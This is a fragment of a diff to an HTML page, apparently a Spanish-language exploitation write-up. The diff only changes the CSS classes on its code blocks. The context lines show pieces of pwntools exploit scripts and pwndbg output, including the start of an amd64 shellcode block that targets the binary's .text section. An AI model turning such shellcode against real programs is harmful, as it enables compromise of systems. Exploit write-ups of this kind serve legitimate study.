 pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from </span><span class="p">pwn</span><span class="o"> import</span><span class="p"> gdb, asm, p64, log
 
@@ -2034,7 +2033,7 @@ LEGEND:</span><span class="am"> STACK</span><span class="p"> |</span><span class
 </span><span class="ro">pwndbg></span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="p">shellcode </span><span class="o">= </span><span class="p">asm(</span><span class="no">f</span><span class="s">"""
     mov rdi, </span><span class="p">{</span><span class="no">hex</span><span class="p">(binary_base</span><span class="o"> +</span><span class="mi"> 0x36000</span><span class="p">)} </span><span class="s"># $rdi = .text
     mov rsi, 0x20000                      # $rsi = size
@@ -2057,7 +2056,7 @@ LEGEND:</span><span class="am"> STACK</span><span class="p"> |</span><span class
 """</span><span class="p">,</span><span class="ra"> arch</span><span class="o">=</span><span class="s">"amd64"</span><span class="p">)</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="python"><div class="highlight"><pre class="highlight">
 <code><span class="c1">#!/usr/bin/python3
 </span><span class="o">from</span><span class="p"> pwn</span><span class="o"> import</span><span class="p"> process, asm, p64, log, hashlib
 
